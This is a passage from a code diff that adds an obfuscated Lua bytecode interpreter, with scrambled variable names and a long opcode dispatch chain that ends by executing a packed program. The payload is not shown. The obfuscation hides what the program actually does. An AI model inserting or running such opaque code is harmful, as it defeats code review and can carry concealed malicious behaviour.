+for Lli01loi01OOo=1,IoLjOji11oOLj do iIlLlj1OjI1II0[Lli01loi01OOo]=iIij0LlO1I1lj[jjO0i0l1+Lli01loi01OOo] end
+local jLjiOILI=I0l10lioI0LOl(jjo1LL0j(IOlOIj1o1jLo1j(iIlLlj1OjI1II0,1,IoLjOji11oOLj)))
+if IllojILjII==0 then
+local lj00lj1iLO=jLjiOILI.n
+for Lli01loi01OOo=1,lj00lj1iLO do iIij0LlO1I1lj[jjO0i0l1+Lli01loi01OOo-1]=jLjiOILI[Lli01loi01OOo] end
+iIl0llIIIOl=jjO0i0l1+lj00lj1iLO
+else
+for Lli01loi01OOo=1,IllojILjII-1 do iIij0LlO1I1lj[jjO0i0l1+Lli01loi01OOo-1]=jLjiOILI[Lli01loi01OOo] end
+end
+elseif jojIoLIIlL==42 then
+for Lli01loi01OOo=jjO0i0l1,jjO0i0l1+i1IIlLLiILoLjj do iIij0LlO1I1lj[Lli01loi01OOo]=nil end
+elseif jojIoLIIlL==2 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj]*iIij0LlO1I1lj[IllojILjII]
+elseif jojIoLIIlL==21 then
+i1LIjI1ljLoo00[jOlIIL100iOO(LjOolIj1o1IoL,i0LjlO,i1IIlLLiILoLjj+1)]=iIij0LlO1I1lj[jjO0i0l1]
+elseif jojIoLIIlL==30 then
+local jjo1LL0j=IOillIOIOL1ijj[i1IIlLLiILoLjj+1]
+local iIlLlj1OjI1II0={}
+local jLjiOILI=jjo1LL0j[6]
+for Lli01loi01OOo=1,#jLjiOILI do
+local lj00lj1iLO=jLjiOILI[Lli01loi01OOo]
+if lj00lj1iLO[1]==1 then iIlLlj1OjI1II0[Lli01loi01OOo]=iIij0LlO1I1lj[lj00lj1iLO[2]] else iIlLlj1OjI1II0[Lli01loi01OOo]=l01oLlo11LLjij[lj00lj1iLO[2]+1] end
+end
+iIij0LlO1I1lj[jjO0i0l1]=II01j0Li1Ijii(jjo1LL0j,iIlLlj1OjI1II0)
+elseif jojIoLIIlL==7 then
+l1O1Lojj0lIO=i1IIlLLiILoLjj+1
+elseif jojIoLIIlL==31 then
+local IoLjOji11oOLj
+if i1IIlLLiILoLjj==0 then IoLjOji11oOLj=iIl0llIIIOl-jjO0i0l1-1 else IoLjOji11oOLj=i1IIlLLiILoLjj end
+local jjo1LL0j=iIij0LlO1I1lj[jjO0i0l1]
+for Lli01loi01OOo=1,IoLjOji11oOLj do jjo1LL0j[IllojILjII+Lli01loi01OOo]=iIij0LlO1I1lj[jjO0i0l1+Lli01loi01OOo] end
+elseif jojIoLIIlL==17 then
+iIij0LlO1I1lj[jjO0i0l1]=l01oLlo11LLjij[i1IIlLLiILoLjj+1][1]
+elseif jojIoLIIlL==13 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[jjO0i0l1]+iIij0LlO1I1lj[jjO0i0l1+2]
+local jjo1LL0j=iIij0LlO1I1lj[jjO0i0l1+2]
+if (jjo1LL0j>0 and iIij0LlO1I1lj[jjO0i0l1]<=iIij0LlO1I1lj[jjO0i0l1+1]) or (jjo1LL0j<=0 and iIij0LlO1I1lj[jjO0i0l1]>=iIij0LlO1I1lj[jjO0i0l1+1]) then iIij0LlO1I1lj[jjO0i0l1+3]=iIij0LlO1I1lj[jjO0i0l1]; l1O1Lojj0lIO=i1IIlLLiILoLjj+1 end
+elseif jojIoLIIlL==38 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj]/iIij0LlO1I1lj[IllojILjII]
+elseif jojIoLIIlL==6 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj]
+elseif jojIoLIIlL==36 then
+if (not not iIij0LlO1I1lj[jjO0i0l1])==(i1IIlLLiILoLjj~=0) then l1O1Lojj0lIO=IllojILjII+1 end
+elseif jojIoLIIlL==37 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[jjO0i0l1]-iIij0LlO1I1lj[jjO0i0l1+2]; l1O1Lojj0lIO=i1IIlLLiILoLjj+1
+elseif jojIoLIIlL==41 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj]-iIij0LlO1I1lj[IllojILjII]
+elseif jojIoLIIlL==29 then
+iIij0LlO1I1lj[jjO0i0l1]=(iIij0LlO1I1lj[i1IIlLLiILoLjj]>=iIij0LlO1I1lj[IllojILjII])
+elseif jojIoLIIlL==40 then
+iIij0LlO1I1lj[jjO0i0l1]=((iIij0LlO1I1lj[jjO0i0l1] or 0)+i1IIlLLiILoLjj)%(IllojILjII+1)
+elseif jojIoLIIlL==34 then
+iIij0LlO1I1lj[jjO0i0l1]=i1LIjI1ljLoo00[jOlIIL100iOO(LjOolIj1o1IoL,i0LjlO,i1IIlLLiILoLjj+1)]
+elseif jojIoLIIlL==12 then
+iIij0LlO1I1lj[jjO0i0l1]=(i1IIlLLiILoLjj~=0)
+elseif jojIoLIIlL==24 then
+iIij0LlO1I1lj[jjO0i0l1]={}
+elseif jojIoLIIlL==25 then
+iIij0LlO1I1lj[jjO0i0l1]=(iIij0LlO1I1lj[i1IIlLLiILoLjj]~=iIij0LlO1I1lj[IllojILjII])
+elseif jojIoLIIlL==5 then
+iIij0LlO1I1lj[jjO0i0l1]=-iIij0LlO1I1lj[i1IIlLLiILoLjj]
+elseif jojIoLIIlL==43 then
+l01oLlo11LLjij[i1IIlLLiILoLjj+1][1]=iIij0LlO1I1lj[jjO0i0l1]
+elseif jojIoLIIlL==28 then
+iIij0LlO1I1lj[i1IIlLLiILoLjj][1]=iIij0LlO1I1lj[jjO0i0l1]
+elseif jojIoLIIlL==26 then
+local IoLjOji11oOLj
+if i1IIlLLiILoLjj==0 then IoLjOji11oOLj=iIl0llIIIOl-jjO0i0l1 else IoLjOji11oOLj=i1IIlLLiILoLjj-1 end
+local iIlLlj1OjI1II0={}
+for Lli01loi01OOo=1,IoLjOji11oOLj do iIlLlj1OjI1II0[Lli01loi01OOo]=iIij0LlO1I1lj[jjO0i0l1+Lli01loi01OOo-1] end
+return IOlOIj1o1jLo1j(iIlLlj1OjI1II0,1,IoLjOji11oOLj)
+elseif jojIoLIIlL==22 then
+iIij0LlO1I1lj[jjO0i0l1]=(iIij0LlO1I1lj[i1IIlLLiILoLjj]==iIij0LlO1I1lj[IllojILjII])
+elseif jojIoLIIlL==39 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj][iIij0LlO1I1lj[IllojILjII]]
+elseif jojIoLIIlL==23 then
+iIij0LlO1I1lj[jjO0i0l1+1]=iIij0LlO1I1lj[i1IIlLLiILoLjj]; iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj][iIij0LlO1I1lj[IllojILjII]]
+elseif jojIoLIIlL==14 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj][1]
+elseif jojIoLIIlL==15 then
+iIij0LlO1I1lj[jjO0i0l1]={iIij0LlO1I1lj[i1IIlLLiILoLjj]}
+elseif jojIoLIIlL==8 then
+iIij0LlO1I1lj[jjO0i0l1]=(iIij0LlO1I1lj[i1IIlLLiILoLjj]<=iIij0LlO1I1lj[IllojILjII])
+elseif jojIoLIIlL==19 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj]+iIij0LlO1I1lj[IllojILjII]
+elseif jojIoLIIlL==4 then
+iIij0LlO1I1lj[jjO0i0l1]=(iIij0LlO1I1lj[i1IIlLLiILoLjj]-iIij0LlO1I1lj[i1IIlLLiILoLjj]%iIij0LlO1I1lj[IllojILjII])/iIij0LlO1I1lj[IllojILjII]
+elseif jojIoLIIlL==35 then
+local jjo1LL0j=iIij0LlO1I1lj[jjO0i0l1]
+local I11LLj0=iIij0LlO1I1lj[jjO0i0l1+1]
+local i0oijL00j0=iIij0LlO1I1lj[jjO0i0l1+2]
+local jLjiOILI=I0l10lioI0LOl(jjo1LL0j(I11LLj0,i0oijL00j0))
+local lj00lj1iLO=jLjiOILI[1]
+if lj00lj1iLO~=nil then
+iIij0LlO1I1lj[jjO0i0l1+2]=lj00lj1iLO
+for Lli01loi01OOo=1,i1IIlLLiILoLjj do iIij0LlO1I1lj[jjO0i0l1+3+Lli01loi01OOo-1]=jLjiOILI[Lli01loi01OOo] end
+l1O1Lojj0lIO=IllojILjII+1
+end
+elseif jojIoLIIlL==32 then
+iIij0LlO1I1lj[jjO0i0l1][iIij0LlO1I1lj[i1IIlLLiILoLjj]]=iIij0LlO1I1lj[IllojILjII]
+elseif jojIoLIIlL==10 then
+if i1IIlLLiILoLjj==0 then
+for Lli01loi01OOo=1,IO1jLoOIjoioji do iIij0LlO1I1lj[jjO0i0l1+Lli01loi01OOo-1]=ij0OiL[Lli01loi01OOo] end
+iIl0llIIIOl=jjO0i0l1+IO1jLoOIjoioji
+else
+for Lli01loi01OOo=1,i1IIlLLiILoLjj-1 do iIij0LlO1I1lj[jjO0i0l1+Lli01loi01OOo-1]=ij0OiL[Lli01loi01OOo] end
+end
+elseif jojIoLIIlL==1 then
+iIij0LlO1I1lj[jjO0i0l1]=(iIij0LlO1I1lj[i1IIlLLiILoLjj]>iIij0LlO1I1lj[IllojILjII])
+elseif jojIoLIIlL==33 then
+iIij0LlO1I1lj[jjO0i0l1]=iIij0LlO1I1lj[i1IIlLLiILoLjj]%iIij0LlO1I1lj[IllojILjII]
+else iol1j1jLojo0L0() end
+end
+return lIIoiii0IloiI
+end
+return iIi1Oj1O01Lo1I(L11IjI0ILjI,{},I0l10lioI0LOl(...))
